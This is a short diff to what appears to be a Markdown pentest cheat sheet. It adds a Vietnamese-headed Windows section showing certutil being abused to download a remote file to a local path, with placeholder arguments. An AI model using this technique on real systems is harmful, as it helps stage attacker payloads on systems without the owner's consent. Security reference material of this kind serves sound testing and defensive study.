@@ -18,6 +18,10 @@ ss -tulnp
 ```powershell
 whoami /all
 ```
+### Windows: Lợi dụng trình quản lý chứng chỉ số Certutil để tải file
+```powershell
+certutil -urlcache -split -f <remote_path> <local_path>
+```
 
 ## Tool
 
